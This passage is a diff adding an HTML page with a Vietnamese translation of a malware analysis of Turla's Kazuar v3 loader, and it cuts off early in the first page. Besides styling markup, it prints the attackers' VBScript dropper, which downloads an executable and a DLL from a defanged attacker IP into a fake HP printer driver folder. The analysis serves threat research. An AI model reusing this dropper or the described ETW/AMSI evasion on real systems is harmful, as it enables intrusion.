@@ -1,0 +1,1787 @@
+<!DOCTYPE html>
+<html lang="vi">
+<head>
+<meta http-equiv="Content-Security-Policy" data-luka-csp="1" content="default-src 'none'; img-src data:; style-src 'unsafe-inline' https://fonts.googleapis.com; font-src https://fonts.gstatic.com data:; script-src 'sha256-KSIObls1vqWVphhi2J6EVLkBkKec7tGcdnUpP0gO8wg='; connect-src 'none'; object-src 'none'; frame-src 'none'; base-uri 'none'; form-action 'none';">
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>Turla Kazuar v3 Loader - Phan tich Ma doc</title>
+<style>
+@import url('https://fonts.googleapis.com/css2?family=Inter:ital,opsz,wght@0,14..32,400..800;1,14..32,400..700&family=JetBrains+Mono:ital,wght@0,400;0,500;0,600;1,400&family=Source+Serif+4:ital,opsz,wght@0,8..60,400..700;1,8..60,400..700&display=swap');
+
+:root {
+    --font-sans: 'Inter', 'Segoe UI', Roboto, 'Noto Sans', Arial, sans-serif;
+    --font-serif: 'Source Serif 4', 'Noto Serif', Georgia, 'Times New Roman', serif;
+    --font-mono: 'JetBrains Mono', Consolas, 'Courier New', monospace;
+    --font-body: var(--font-sans);
+    --font-heading: var(--font-sans);
+    --page-width: 840px;
+    --page-pad-x: 48px;
+
+    /* Bảng màu tài liệu (tự động đảo sang Dịu mắt / Tối nhờ Reader Shell) */
+    --doc-canvas: #eef2f6;
+    --doc-paper: #ffffff;
+    --doc-surface: #f8fafc;
+    --doc-ink: #1e293b;
+    --doc-heading: #0f172a;
+    --doc-muted: #475569;
+    --doc-primary: #1d4ed8;
+    --doc-accent: #0369a1;
+    --doc-border: #cbd5e1;
+    --doc-th-bg: #f1f5f9;
+    --callout-warn-bg: #fffbeb;
+    --callout-tip-bg: #ecfdf5;
+    --callout-danger-bg: #fef2f2;
+
+    /* Màu chữ code inline & khối code */
+    --code-inline-bg: #f1f5f9;
+    --code-inline-fg: #0c4a6e;
+    --code-bg: #f8fafc;
+    --code-fg: #1e293b;
+    --code-border: #dbe2ea;
+    --tok-kw: #7c3aed;
+    --tok-type: #0f766e;
+    --tok-fn: #0369a1;
+    --tok-str: #15803d;
+    --tok-num: #c2410c;
+    --tok-reg: #be185d;
+    --tok-pp: #9333ea;
+    --tok-cmt: #64748b;
+}
+
+*, *::before, *::after { box-sizing: border-box; }
+
+html { font-size: 18px; }
+
+body {
+    margin: 0;
+    padding: 28px 16px;
+    background-color: var(--doc-canvas);
+    color: var(--doc-ink);
+    font-family: var(--font-body);
+    font-size: 1rem;
+    line-height: 1.62;
+    overflow-wrap: break-word;
+}
+
+.pdf-page {
+    width: 100%;
+    max-width: var(--page-width);
+    height: auto;
+    margin: 0 auto 28px;
+    padding: 40px var(--page-pad-x);
+    background-color: var(--doc-paper);
+    border: 1px solid var(--doc-border);
+    border-radius: 6px;
+    box-shadow: 0 4px 18px rgba(15, 23, 42, 0.08);
+}
+
+h1, h2, h3, h4, h5, h6 {
+    font-family: var(--font-heading);
+    color: var(--doc-heading);
+    line-height: 1.28;
+    margin-top: 1.35em;
+    margin-bottom: 0.55em;
+    break-after: avoid;
+    page-break-after: avoid;
+}
+h1 { font-size: 1.78rem; font-weight: 800; letter-spacing: -0.02em; margin-top: 0.25em; }
+h2 { font-size: 1.32rem; font-weight: 700; padding-bottom: 0.28em; border-bottom: 2px solid var(--doc-border); }
+h3 { font-size: 1.1rem; font-weight: 700; color: var(--doc-primary); }
+h4 { font-size: 1rem; font-weight: 700; color: var(--doc-heading); }
+
+.pdf-page > :first-child { margin-top: 0; }
+p { margin: 0 0 0.88em; }
+a { color: var(--doc-primary); text-decoration: underline; text-underline-offset: 2px; }
+a:hover { color: var(--doc-accent); }
+
+.article-meta {
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: 10px 16px;
+    font-size: 0.84rem;
+    color: var(--doc-muted);
+    margin: 0 0 1.25rem;
+    padding-bottom: 0.9rem;
+    border-bottom: 1px solid var(--doc-border);
+}
+.meta-badge {
+    display: inline-block;
+    font-family: var(--font-mono);
+    font-size: 0.74rem;
+    font-weight: 600;
+    padding: 2px 8px;
+    border-radius: 999px;
+    background: var(--doc-surface);
+    border: 1px solid var(--doc-border);
+    color: var(--doc-primary);
+}
+
+.running-header {
+    font-family: var(--font-sans);
+    font-size: 0.78rem;
+    color: var(--doc-muted);
+    border-bottom: 1px solid var(--doc-border);
+    padding-bottom: 6px;
+    margin-bottom: 20px;
+    display: flex;
+    justify-content: space-between;
+    gap: 12px;
+    font-style: italic;
+}
+.running-header > :last-child, .page-footer > :last-child { flex-shrink: 0; white-space: nowrap; }
+
+.page-footer {
+    margin-top: 26px;
+    padding-top: 10px;
+    border-top: 1px solid var(--doc-border);
+    font-family: var(--font-sans);
+    font-size: 0.78rem;
+    color: var(--doc-muted);
+    display: flex;
+    justify-content: space-between;
+    gap: 12px;
+}
+
+ul, ol { margin: 0 0 0.95em; padding-left: 1.45em; }
+li { margin-bottom: 0.42em; }
+li > ul, li > ol { margin-top: 0.35em; margin-bottom: 0.25em; }
+
+.table-wrapper { width: 100%; overflow-x: auto; margin: 1rem 0; -webkit-overflow-scrolling: touch; }
+table { width: 100%; border-collapse: collapse; font-family: var(--font-sans); font-size: 0.84rem; margin: 1rem 0; font-variant-numeric: tabular-nums; }
+.table-wrapper > table { margin: 0; }
+tr { break-inside: avoid; page-break-inside: avoid; }
+th, td { border: 1px solid var(--doc-border); padding: 7px 10px; text-align: left; vertical-align: top; }
+th { background-color: var(--doc-th-bg); font-weight: 600; color: var(--doc-heading); }
+.ws-nowrap { white-space: nowrap; }
+.hash-cell { font-family: var(--font-mono); font-size: 0.76rem; word-break: break-all; }
+
+.callout {
+    border: 1px solid var(--doc-border);
+    border-left: 4px solid var(--doc-primary);
+    background-color: var(--doc-surface);
+    border-radius: 6px;
+    padding: 12px 16px;
+    margin: 1rem 0;
+    font-size: 0.92rem;
+    break-inside: avoid;
+    page-break-inside: avoid;
+}
+.callout p:last-child { margin-bottom: 0; }
+.callout.is-tip { border-left-color: #059669; background-color: var(--callout-tip-bg); }
+.callout.is-warning { border-left-color: #d97706; background-color: var(--callout-warn-bg); }
+
+/* Sơ đồ kỹ thuật Nhóm A (Pure HTML/CSS) */
+.diagram-box {
+    margin: 1.15rem 0;
+    padding: 16px 18px;
+    background-color: var(--doc-surface);
+    border: 1px solid var(--doc-border);
+    border-radius: 8px;
+    break-inside: avoid;
+    page-break-inside: avoid;
+}
+.diagram-title {
+    font-family: var(--font-sans);
+    font-size: 0.86rem;
+    font-weight: 700;
+    color: var(--doc-heading);
+    text-transform: uppercase;
+    letter-spacing: 0.03em;
+    margin: 0 0 12px;
+    display: flex;
+    align-items: center;
+    gap: 8px;
+}
+.diagram-flow {
+    display: flex;
+    flex-direction: column;
+    gap: 0;
+}
+.diag-node {
+    background-color: var(--doc-paper);
+    border: 1px solid var(--doc-border);
+    border-left: 4px solid var(--doc-primary);
+    border-radius: 6px;
+    padding: 10px 14px;
+    font-size: 0.86rem;
+    line-height: 1.48;
+}
+.diag-node.stage-entry { border-left-color: #64748b; }
+.diag-node.stage-1 { border-left-color: #16a34a; }
+.diag-node.stage-2 { border-left-color: #2563eb; }
+.diag-node.stage-3 { border-left-color: #dc2626; }
+.diag-node.stage-warn { border-left-color: #d97706; }
+.diag-node-hdr {
+    font-weight: 700;
+    color: var(--doc-heading);
+    margin-bottom: 3px;
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+    flex-wrap: wrap;
+}
+.diag-pill {
+    font-family: var(--font-mono);
+    font-size: 0.72rem;
+    font-weight: 600;
+    padding: 1px 7px;
+    border-radius: 999px;
+    border: 1px solid var(--doc-border);
+    background: var(--doc-surface);
+    color: var(--doc-muted);
+}
+.diag-arrow {
+    display: flex;
+    align-items: center;
+    justify-content: center;
+    padding: 4px 0;
+    color: var(--doc-muted);
+    font-family: var(--font-mono);
+    font-size: 0.78rem;
+    font-weight: 600;
+}
+.diag-grid-2 {
+    display: grid;
+    grid-template-columns: 1fr 1fr;
+    gap: 10px;
+}
+.diag-grid-3 {
+    display: grid;
+    grid-template-columns: repeat(3, 1fr);
+    gap: 10px;
+}
+.diag-kv-list {
+    list-style: none;
+    margin: 6px 0 0;
+    padding: 0;
+    font-size: 0.82rem;
+}
+.diag-kv-list li {
+    margin-bottom: 4px;
+    padding-left: 12px;
+    position: relative;
+}
+.diag-kv-list li::before {
+    content: "›";
+    position: absolute;
+    left: 0;
+    color: var(--doc-primary);
+    font-weight: 700;
+}
+
+/* Mã nguồn & Tô màu Cú pháp (Pure CSS) */
+pre {
+    background: var(--code-bg);
+    color: var(--code-fg);
+    border: 1px solid var(--code-border);
+    border-radius: 6px;
+    padding: 12px 14px;
+    overflow-x: auto;
+    font-size: 0.8rem;
+    line-height: 1.48;
+    tab-size: 4;
+    white-space: pre;
+    margin: 0.9rem 0;
+    text-align: left;
+}
+pre.code-dark {
+    --code-bg: #161b22;
+    --code-fg: #e6edf3;
+    --code-border: #30363d;
+    --tok-kw: #ff7b72;
+    --tok-type: #4ec9b0;
+    --tok-fn: #79c0ff;
+    --tok-str: #a5d6ff;
+    --tok-num: #f0883e;
+    --tok-reg: #ffa657;
+    --tok-pp: #d2a8ff;
+    --tok-cmt: #8b949e;
+}
+code {
+    font-family: var(--font-mono);
+    font-size: 0.86em;
+    background: var(--code-inline-bg);
+    color: var(--code-inline-fg);
+    padding: 1px 4px;
+    border-radius: 3px;
+}
+pre code { background: transparent; color: inherit; padding: 0; font-size: 1em; }
+.tok-kw   { color: var(--tok-kw); font-weight: 600; }
+.tok-type { color: var(--tok-type); }
+.tok-fn   { color: var(--tok-fn); }
+.tok-str  { color: var(--tok-str); }
+.tok-num  { color: var(--tok-num); }
+.tok-reg  { color: var(--tok-reg); font-weight: 500; }
+.tok-pp   { color: var(--tok-pp); font-weight: 500; }
+.tok-cmt  { color: var(--tok-cmt); font-style: italic; }
+
+.ioc-list code {
+    word-break: break-all;
+}
+
+@media screen and (max-width: 720px) {
+    .pdf-page { padding: 24px 18px; }
+    .diag-grid-2, .diag-grid-3 { grid-template-columns: 1fr; }
+}
+
+@media print {
+    @page { size: A4; margin: 10mm 14mm; }
+    html { font-size: 10.5pt; }
+    body { background: #ffffff !important; padding: 0 !important; }
+    pre { -webkit-print-color-adjust: exact; print-color-adjust: exact; }
+    .pdf-page {
+        width: 100% !important;
+        max-width: 100% !important;
+        margin: 0 0 12mm !important;
+        padding: 0 !important;
+        border: none !important;
+        box-shadow: none !important;
+        border-radius: 0 !important;
+    }
+    .pdf-page.print-break-after { break-after: page; page-break-after: always; }
+}
+</style>
+<style data-reader-shell="1">
+/* kaiversus-translate-cybersec Dual-Mode Reader Shell: Sidebar ToC + Light/Sepia/Dark Theme + Lightbox */
+:root {
+    --rsfv-sidebar-w: 276px;
+    --rsfv-bg: #ffffff;
+    --rsfv-surface: #f8fafc;
+    --rsfv-text: #1e293b;
+    --rsfv-muted: #526071;
+    --rsfv-accent: #0f5f8c;
+    --rsfv-border: #dbe2ea;
+    --rsfv-active-bg: rgba(15, 95, 140, 0.11);
+    --rsfv-shadow: 0 4px 16px rgba(15, 23, 42, 0.10);
+}
+
+/* Unified Sepia & Dark theme variables for BOTH 1-column and Preserve-Layout (.pdf-page) modes */
+body[data-theme="sepia"] {
+    --rsfv-bg: #f6f1e3;
+    --rsfv-surface: #ede5d0;
+    --rsfv-text: #2e261e;
+    --rsfv-muted: #615344;
+    --rsfv-accent: #8c4a1c;
+    --rsfv-border: #d9ceb4;
+    --rsfv-active-bg: rgba(140, 74, 28, 0.12);
+    --bg: #f6f1e3;
+    --surface: #ede5d0;
+    --text: #2e261e;
+    --muted: #615344;
+    --accent: #8c4a1c;
+    --border: #d9ceb4;
+    --doc-canvas: #e9e0ca;
+    --doc-paper: #f7f2e5;
+    --doc-surface: #eee6d3;
+    --doc-ink: #2e261e;
+    --doc-heading: #1f1812;
+    --doc-muted: #615344;
+    --doc-primary: #8c4a1c;
+    --doc-accent: #8c4a1c;
+    --doc-border: #d5c8aa;
+    --doc-th-bg: #eae0c9;
+    --callout-warn-bg: #f4ead1;
+    --callout-tip-bg: #e7eedd;
+    --callout-danger-bg: #f4e2de;
+    --code-bg: #ebe2cb;
+    --code-fg: #2b2118;
+    --code-border: #d4c6a6;
+    --code-inline-bg: #ebe2cb;
+    --code-inline-fg: #7c2d12;
+    --tok-kw: #6d28d9;
+    --tok-type: #115e59;
+    --tok-fn: #075985;
+    --tok-str: #166534;
+    --tok-num: #9a3412;
+    --tok-reg: #9d174d;
+    --tok-pp: #7e22ce;
+    --tok-cmt: #786754;
+}
+
+body[data-theme="dark"] {
+    --rsfv-bg: #161b22;
+    --rsfv-surface: #1e2530;
+    --rsfv-text: #d4dce8;
+    --rsfv-muted: #93a0b2;
+    --rsfv-accent: #58b4ff;
+    --rsfv-border: #303845;
+    --rsfv-active-bg: rgba(88, 180, 255, 0.14);
+    --rsfv-shadow: 0 6px 22px rgba(0, 0, 0, 0.45);
+    --bg: #11161d;
+    --surface: #1a212b;
+    --text: #d4dce8;
+    --muted: #93a0b2;
+    --accent: #58b4ff;
+    --border: #303845;
+    --doc-canvas: #0d1117;
+    --doc-paper: #161b22;
+    --doc-surface: #1d2430;
+    --doc-ink: #d4dce8;
+    --doc-heading: #f0f6fc;
+    --doc-muted: #93a0b2;
+    --doc-primary: #58b4ff;
+    --doc-accent: #58b4ff;
+    --doc-border: #303845;
+    --doc-th-bg: #212936;
+    --callout-warn-bg: #2a2112;
+    --callout-tip-bg: #0f2922;
+    --callout-danger-bg: #2d1619;
+    --code-bg: #0f141a;
+    --code-fg: #e6edf3;
+    --code-border: #30363d;
+    --code-inline-bg: #212936;
+    --code-inline-fg: #79c0ff;
+    --tok-kw: #ff7b72;
+    --tok-type: #4ec9b0;
+    --tok-fn: #79c0ff;
+    --tok-str: #a5d6ff;
+    --tok-num: #f0883e;
+    --tok-reg: #ffa657;
+    --tok-pp: #d2a8ff;
+    --tok-cmt: #8b949e;
+}
+
+/* Defensive Dark/Sepia overrides so preserve-layout pages with custom borders/backgrounds switch cleanly */
+body[data-theme="dark"] { background-color: var(--doc-canvas) !important; color: var(--doc-ink) !important; }
+body[data-theme="dark"] .pdf-page { background-color: var(--doc-paper) !important; border-color: var(--doc-border) !important; color: var(--doc-ink) !important; box-shadow: 0 6px 24px rgba(0, 0, 0, 0.45) !important; }
+body[data-theme="dark"] h1, body[data-theme="dark"] h2, body[data-theme="dark"] h3, body[data-theme="dark"] h4, body[data-theme="dark"] h5, body[data-theme="dark"] h6 { color: var(--doc-heading) !important; }
+body[data-theme="dark"] a { color: var(--doc-accent) !important; }
+body[data-theme="dark"] th { background-color: var(--doc-th-bg) !important; color: var(--doc-heading) !important; border-color: var(--doc-border) !important; }
+body[data-theme="dark"] td { border-color: var(--doc-border) !important; }
+body[data-theme="dark"] .callout, body[data-theme="dark"] .callout-box, body[data-theme="dark"] blockquote { background-color: var(--doc-surface) !important; border-color: var(--doc-border) !important; border-left-color: var(--doc-primary) !important; color: var(--doc-ink) !important; }
+body[data-theme="dark"] .callout.is-warning, body[data-theme="dark"] .callout-box.is-warning { background-color: var(--callout-warn-bg) !important; border-left-color: #f59e0b !important; }
+body[data-theme="dark"] .callout.is-tip { background-color: var(--callout-tip-bg) !important; border-left-color: #10b981 !important; }
+body[data-theme="dark"] .callout.is-danger { background-color: var(--callout-danger-bg) !important; border-left-color: #ef4444 !important; }
+body[data-theme="dark"] .running-header, body[data-theme="dark"] .footnotes, body[data-theme="dark"] figcaption, body[data-theme="dark"] .table-note { color: var(--doc-muted) !important; border-color: var(--doc-border) !important; }
+body[data-theme="dark"] pre { background-color: var(--code-bg) !important; color: var(--code-fg) !important; border-color: var(--code-border) !important; }
+body[data-theme="dark"] code { background-color: var(--code-inline-bg) !important; color: var(--code-inline-fg) !important; }
+body[data-theme="dark"] pre code { background-color: transparent !important; color: inherit !important; }
+body[data-theme="dark"] figure img, body[data-theme="dark"] .pdf-page img { filter: brightness(0.94) contrast(1.03); border-color: var(--doc-border) !important; }
+
+body[data-theme="sepia"] { background-color: var(--doc-canvas) !important; color: var(--doc-ink) !important; }
+body[data-theme="sepia"] .pdf-page { background-color: var(--doc-paper) !important; border-color: var(--doc-border) !important; color: var(--doc-ink) !important; }
+body[data-theme="sepia"] th { background-color: var(--doc-th-bg) !important; color: var(--doc-heading) !important; border-color: var(--doc-border) !important; }
+body[data-theme="sepia"] td { border-color: var(--doc-border) !important; }
+body[data-theme="sepia"] .callout, body[data-theme="sepia"] .callout-box { background-color: var(--doc-surface) !important; border-color: var(--doc-border) !important; }
+
+/* Preserve 1-column max-width ONLY when NOT in preserve-layout (.pdf-page) mode */
+body:not(.rsfv-layout-mode) { max-width: 740px; }
+body.rsfv-layout-mode .rsfv-width-ctrl { display: none !important; }
+
+/* Smooth layout shift when desktop sidebar is pinned open */
+body { transition: padding-left 0.2s ease, background-color 0.2s ease, color 0.2s ease; }
+@media screen and (min-width: 1160px) {
+    body.rsfv-sidebar-open { padding-left: calc(var(--rsfv-sidebar-w) + 24px) !important; }
+}
+
+/* Sticky Left Sidebar Table of Contents */
+.rsfv-sidebar {
+    position: fixed;
+    top: 0;
+    left: 0;
+    bottom: 0;
+    width: var(--rsfv-sidebar-w);
+    z-index: 900;
+    background: var(--rsfv-bg);
+    color: var(--rsfv-text);
+    border-right: 1px solid var(--rsfv-border);
+    box-shadow: var(--rsfv-shadow);
+    display: flex;
+    flex-direction: column;
+    font-family: 'Inter', 'Segoe UI', Roboto, Arial, sans-serif;
+    font-size: 14px;
+    line-height: 1.4;
+    transform: translateX(-102%);
+    transition: transform 0.2s ease, background-color 0.2s ease, border-color 0.2s ease;
+}
+body.rsfv-sidebar-open .rsfv-sidebar { transform: translateX(0); }
+
+.rsfv-sidebar-hdr {
+    display: flex;
+    align-items: center;
+    justify-content: space-between;
+    gap: 8px;
+    padding: 12px 14px;
+    border-bottom: 1px solid var(--rsfv-border);
+    background: var(--rsfv-surface);
+    flex-shrink: 0;
+}
+.rsfv-sidebar-title { font-weight: 700; font-size: 14px; color: var(--rsfv-accent); letter-spacing: 0.01em; }
+.rsfv-sidebar-list {
+    list-style: none;
+    margin: 0;
+    padding: 10px 8px 24px;
+    overflow-y: auto;
+    flex: 1;
+}
+.rsfv-sidebar-list li { margin: 2px 0; }
+.rsfv-sidebar-list a {
+    display: flex;
+    align-items: baseline;
+    justify-content: space-between;
+    gap: 8px;
+    padding: 6px 10px;
+    border-radius: 6px;
+    text-decoration: none;
+    color: var(--rsfv-text) !important;
+    border-left: 3px solid transparent;
+    transition: background-color 0.14s ease, border-color 0.14s ease;
+}
+.rsfv-sidebar-list a:hover { background: var(--rsfv-surface); }
+.rsfv-sidebar-list a.active {
+    background: var(--rsfv-active-bg);
+    border-left-color: var(--rsfv-accent);
+    color: var(--rsfv-accent) !important;
+    font-weight: 600;
+}
+.rsfv-toc-text { overflow-wrap: anywhere; }
+.rsfv-toc-pg { flex-shrink: 0; font-size: 11px; color: var(--rsfv-muted); font-variant-numeric: tabular-nums; }
+.rsfv-toc-h1 a { font-weight: 700; font-size: 13.5px; }
+.rsfv-toc-h2 a { padding-left: 14px; font-size: 13px; }
+.rsfv-toc-h3 a { padding-left: 24px; font-size: 12.5px; color: var(--rsfv-muted) !important; }
+
+.rsfv-backdrop {
+    position: fixed;
+    inset: 0;
+    z-index: 880;
+    background: rgba(15, 23, 42, 0.42);
+    display: none;
+}
+@media screen and (max-width: 1159px) {
+    body.rsfv-sidebar-open .rsfv-backdrop { display: block; }
+}
+
+/* Floating Compact Top Bar (ToC toggle + Theme Switcher + Width/Print) */
+.rsfv-toolbar {
+    position: sticky;
+    top: 10px;
+    z-index: 850;
+    max-width: var(--page-width, 780px);
+    margin: 0 auto 16px;
+    display: flex;
+    flex-wrap: wrap;
+    align-items: center;
+    gap: 6px;
+    padding: 8px 12px;
+    background: var(--rsfv-bg);
+    color: var(--rsfv-text);
+    border: 1px solid var(--rsfv-border);
+    border-radius: 10px;
+    box-shadow: var(--rsfv-shadow);
+    font-family: 'Inter', 'Segoe UI', Roboto, Arial, sans-serif;
+    font-size: 13px;
+}
+.rsfv-toolbar-spacer { flex: 1; min-width: 8px; }
+.rsfv-btn {
+    cursor: pointer;
+    background: var(--rsfv-surface);
+    color: var(--rsfv-text);
+    border: 1px solid var(--rsfv-border);
+    border-radius: 6px;
+    padding: 4px 10px;
+    font-family: inherit;
+    font-size: 13px;
+    line-height: 1.35;
+    transition: background-color 0.14s ease, color 0.14s ease, border-color 0.14s ease;
+}
+.rsfv-btn:hover { border-color: var(--rsfv-accent); }
+.rsfv-btn.active { background: var(--rsfv-accent); color: #ffffff; border-color: var(--rsfv-accent); font-weight: 600; }
+.rsfv-btn:disabled { opacity: 0.45; cursor: not-allowed; }
+.rsfv-theme-group, .rsfv-width-ctrl { display: inline-flex; align-items: center; gap: 4px; }
+.rsfv-width-val { min-width: 54px; text-align: center; font-variant-numeric: tabular-nums; color: var(--rsfv-muted); }
+
+/* Image natural sizing guard (never upscale small images) + Click-to-zoom Lightbox */
+figure img, .pdf-page img, article img { width: auto; max-width: 100%; height: auto; object-fit: contain; cursor: zoom-in; }
+.rsfv-lightbox { position: fixed; inset: 0; z-index: 9999; background: rgba(0, 0, 0, 0.90); display: none; flex-direction: column; align-items: center; justify-content: center; padding: 20px; cursor: zoom-out; }
+.rsfv-lightbox.open { display: flex; }
+.rsfv-lightbox img { width: auto; max-width: 95vw; max-height: 82vh; margin: 0 auto 12px; border-radius: 4px; box-shadow: 0 8px 32px rgba(0, 0, 0, 0.55); object-fit: contain; filter: none !important; cursor: zoom-out; }
+.rsfv-lightbox-cap { color: #f1f5f9; max-width: 860px; text-align: center; font-family: 'Inter', 'Segoe UI', Roboto, Arial, sans-serif; font-size: 14px; line-height: 1.5; overflow-y: auto; max-height: 14vh; }
+
+/* Print Safety: hide UI chrome and restore crisp white print theme */
+@media print {
+    body, body.rsfv-sidebar-open { padding-left: 0 !important; max-width: 100% !important; background: #ffffff !important; color: #000000 !important; }
+    body[data-theme="dark"] .pdf-page, body[data-theme="sepia"] .pdf-page { background: #ffffff !important; color: #000000 !important; box-shadow: none !important; border: none !important; }
+    body[data-theme="dark"] figure img, body[data-theme="dark"] .pdf-page img { filter: none !important; }
+    .rsfv-sidebar, .rsfv-backdrop, .rsfv-toolbar, .rsfv-lightbox { display: none !important; }
+}
+</style>
+</head>
+<body>
+<aside id="rsfv-sidebar" class="rsfv-sidebar" data-reader-shell="sidebar" aria-label="Mục lục tài liệu">
+    <div class="rsfv-sidebar-hdr">
+        <span class="rsfv-sidebar-title">Mục lục</span>
+        <button type="button" class="rsfv-btn" id="rsfv-sidebar-close" title="Thu gọn mục lục">◀</button>
+    </div>
+    <ul id="rsfv-sidebar-list" class="rsfv-sidebar-list"></ul>
+</aside>
+<div id="rsfv-backdrop" class="rsfv-backdrop" aria-hidden="true"></div>
+<div class="rsfv-toolbar" data-reader-shell="toolbar" role="toolbar" aria-label="Tùy chọn hiển thị">
+    <button type="button" class="rsfv-btn" id="rsfv-sidebar-toggle" title="Bật/tắt mục lục">☰ Mục lục</button>
+    <div class="rsfv-width-ctrl" role="group" aria-label="Điều chỉnh độ rộng trang">
+        <button type="button" class="rsfv-btn" id="rsfv-width-dec" data-width-delta="-10" title="Thu gọn độ rộng (-10px)">−</button>
+        <button type="button" class="rsfv-btn rsfv-width-val" id="rsfv-width-reset" title="Đặt lại độ rộng mặc định">740px</button>
+        <button type="button" class="rsfv-btn" id="rsfv-width-inc" data-width-delta="10" title="Mở rộng độ rộng (+10px)">+</button>
+    </div>
+    <span class="rsfv-toolbar-spacer"></span>
+    <div class="rsfv-theme-group" role="group" aria-label="Chọn giao diện sáng tối">
+        <button type="button" class="rsfv-btn active" data-set-theme="light">Sáng</button>
+        <button type="button" class="rsfv-btn" data-set-theme="sepia">Dịu mắt</button>
+        <button type="button" class="rsfv-btn" data-set-theme="dark">Tối</button>
+    </div>
+    <button type="button" class="rsfv-btn" id="rsfv-print-btn">In / PDF</button>
+</div>
+
+<!-- ==================== TRANG 1 ==================== -->
+<section id="pdf-page-1" class="pdf-page print-break-after" data-page="1">
+  <div class="running-header">
+    <span>R136a1 — Phân tích Mã độc</span>
+    <span>14/01/2026</span>
+  </div>
+
+  <h1>COMmand &amp; Evade: Kazuar v3 Loader của Turla</h1>
+  <div class="article-meta">
+    <span>Ngày đăng: <strong>14/01/2026</strong></span>
+    <span class="meta-badge">malware</span>
+    <span>Tác giả: Dominik Reichel</span>
+    <span>Nguồn gốc: <a href="https://r136a1.dev/2026/01/14/command-and-evade-turlas-kazuar-v3-loader/" target="_blank" rel="noopener">r136a1.dev</a></span>
+  </div>
+
+  <p>Bài viết này phân tích phiên bản mới nhất của <strong>Kazuar v3 loader</strong> thuộc nhóm <strong>Turla</strong>, mẫu mã độc từng được khảo sát vào đầu năm 2024. Phiên bản loader nâng cấp khai thác mạnh mẽ <strong>Component Object Model (COM)</strong>, áp dụng các kỹ thuật bypass <strong>Event Tracing for Windows (ETW)</strong> và <strong>Antimalware Scan Interface (AMSI)</strong> không cần vá bộ nhớ (<em>patchless</em>), kết hợp thủ thuật điều hướng luồng thực thi (<em>control flow redirection</em>) cùng nhiều phương pháp khác nhằm qua mặt các giải pháp bảo mật và kéo dài thời gian phân tích. Nhiều khả năng mẫu mã độc này được sử dụng trong cùng chiến dịch mà ESET đã báo cáo trong bài viết về sự hợp tác giữa Gamaredon và Turla, bởi các payload Kazuar v3 được nạp cũng sử dụng nhãn agent <code>AGN-RR-01</code>.</p>
+
+  <h2>Giai đoạn chuẩn bị (Preparing the ground)</h2>
+
+  <p>Chuỗi thực thi bắt đầu bằng một tệp VBScript có vẻ ngoài khá bình thường, được gửi lên VirusTotal dưới tên <code>8RWRLT.vbs</code>. Nguồn gốc triển khai kịch bản này chưa rõ ràng, nhưng mã nguồn sạch sẽ và không bị obfuscate cho thấy nhiều khả năng kẻ tấn công đã triển khai nó trên một hệ thống mà chúng đã có sẵn quyền truy cập từ trước.</p>
+
+  <p>Tệp chứa đoạn mã sau (địa chỉ IP đã được defang):</p>
+
+  <pre class="code-dark"><code><span class="tok-cmt">&#x27;On Error Resume Next</span>
+<span class="tok-kw">const</span> <span class="tok-type">SXH_SERVER_CERT_IGNORE_ALL_SERVER_ERRORS</span> = <span class="tok-num">13056</span>
+host = <span class="tok-str">&quot;https://185.126.255[.]132&quot;</span>
+<span class="tok-kw">Set</span> objFSO = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;Scripting.FileSystemObject&quot;</span>)
+<span class="tok-kw">Set</span> objFolder = objFSO.<span class="tok-fn">CreateFolder</span>(<span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Shell&quot;</span>).<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP&quot;</span>)
+<span class="tok-kw">Set</span> objFolder = objFSO.<span class="tok-fn">CreateFolder</span>(<span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Shell&quot;</span>).<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer&quot;</span>)
+<span class="tok-kw">Set</span> objFolder = objFSO.<span class="tok-fn">CreateFolder</span>(<span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Shell&quot;</span>).<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver&quot;</span>)
+
+conc = host + <span class="tok-str">&quot;/hpbprndi.exe&quot;</span>
+<span class="tok-kw">Set</span> objHTTP = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WinHttp.WinHttpRequest.5.1&quot;</span>)
+<span class="tok-kw">Set</span> WSHShell = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;WScript.Shell&quot;</span>)
+objHttp.Option(<span class="tok-num">4</span>) = <span class="tok-num">13056</span>
+objHTTP.<span class="tok-fn">Open</span> <span class="tok-str">&quot;GET&quot;</span>, conc, <span class="tok-kw">False</span>
+objHttp.<span class="tok-fn">Send</span>
+outFile=WSHShell.<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver\hpbprndi.exe&quot;</span>
+<span class="tok-kw">Set</span> stream = <span class="tok-fn">CreateObject</span>(<span class="tok-str">&quot;ADODB.Stream&quot;</span>)
+stream.Type = <span class="tok-num">1</span>
+stream.<span class="tok-fn">Open</span>
+stream.<span class="tok-fn">Write</span> objHttp.ResponseBody
+stream.<span class="tok-fn">SaveToFile</span> outFile, <span class="tok-num">2</span>
+stream.<span class="tok-fn">Close</span>
+
+conc = host + <span class="tok-str">&quot;/hpbprndiLOC.dll&quot;</span>
+objHttp.Option(<span class="tok-num">4</span>) = <span class="tok-num">13056</span>
+objHTTP.<span class="tok-fn">Open</span> <span class="tok-str">&quot;GET&quot;</span>, conc, <span class="tok-kw">False</span>
+objHttp.<span class="tok-fn">Send</span>
+outFile=WSHShell.<span class="tok-fn">ExpandEnvironmentStrings</span>(<span class="tok-str">&quot;%LOCALAPPDATA%&quot;</span>) + <span class="tok-str">&quot;\Programs\HP\Printer\Driver\hpbprndiLOC.dll&quot;</span>
